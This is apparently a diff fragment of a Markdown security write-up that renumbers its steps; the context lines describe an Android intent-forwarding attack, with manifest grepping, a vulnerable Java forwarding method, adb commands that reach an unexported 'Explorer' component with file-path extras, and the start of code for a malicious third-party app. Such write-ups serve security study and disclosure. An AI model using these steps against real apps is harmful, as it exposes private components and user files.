@@ -25,7 +25,7 @@ grep -i "explorer\|debug\|test\|dev\|admin" decompiled/AndroidManifest.xml
 cat decompiled/res/xml/provider_paths.xml
 ```
 
-2. Identify forwarding pattern:
+1. Identify forwarding pattern:
 
 ```java
 private void proceed(long id) {
@@ -36,7 +36,7 @@ private void proceed(long id) {
 }
 ```
 
-3. Reach unexported component via ADB:
+1. Reach unexported component via ADB:
 
 ```bash
 adb shell am start -n com.example.targetapp/.startActivity \
@@ -44,7 +44,7 @@ adb shell am start -n com.example.targetapp/.startActivity \
   --es "forward_to" "com.example.targetapp.Explorer"
 ```
 
-4. Pass additional extras:
+1. Pass additional extras:
 
 ```bash
 adb shell am start -n com.example.targetapp/.startActivity \
@@ -54,7 +54,7 @@ adb shell am start -n com.example.targetapp/.startActivity \
   --es "to" "/sdcard/Download/"
 ```
 
-5. From malicious third-party app:
+1. From malicious third-party app:
 
 ```java
 Intent intent = new Intent();
